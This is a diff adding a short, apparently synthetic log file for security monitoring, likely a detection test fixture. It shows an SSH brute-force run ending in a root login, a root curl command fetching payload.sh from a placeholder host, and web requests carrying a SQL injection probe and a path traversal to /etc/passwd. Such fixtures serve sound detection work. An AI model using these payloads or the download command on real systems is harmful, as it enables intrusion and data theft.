@@ -1,0 +1,15 @@
+Jan  1 08:12:01 soc-node sshd[2401]: Failed password for root from 203.0.113.7 port 44102 ssh2
+Jan  1 08:12:02 soc-node sshd[2402]: Failed password for invalid user admin from 203.0.113.7 port 44105 ssh2
+Jan  1 08:12:03 soc-node sshd[2403]: Failed password for root from 203.0.113.7 port 44110 ssh2
+Jan  1 08:12:04 soc-node sshd[2404]: Failed password for root from 203.0.113.7 port 44114 ssh2
+Jan  1 08:12:05 soc-node sshd[2405]: Failed password for invalid user deploy from 203.0.113.7 port 44118 ssh2
+Jan  1 08:12:06 soc-node sshd[2406]: Failed password for root from 203.0.113.7 port 44122 ssh2
+Jan  1 08:12:07 soc-node sshd[2407]: Failed password for root from 203.0.113.7 port 44128 ssh2
+Jan  1 08:12:08 soc-node sshd[2408]: Failed password for root from 203.0.113.7 port 44132 ssh2
+Jan  1 08:12:09 soc-node sshd[2409]: Failed password for root from 203.0.113.7 port 44139 ssh2
+Jan  1 08:12:10 soc-node sshd[2410]: Failed password for root from 203.0.113.7 port 44145 ssh2
+Jan  1 08:12:12 soc-node sshd[2411]: Failed password for root from 203.0.113.7 port 44150 ssh2
+Jan  1 08:12:15 soc-node sshd[2412]: Accepted password for root from 203.0.113.7 port 44158 ssh2
+Jan  1 08:12:40 soc-node sudo: root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/curl https://example.invalid/payload.sh
+198.51.100.42 - - [01/Jan/2027:08:13:02 +0000] "GET /api/users?id=1%27%20UNION+SELECT+1,2,3-- HTTP/1.1" 500 512
+198.51.100.42 - - [01/Jan/2027:08:13:05 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 403 188
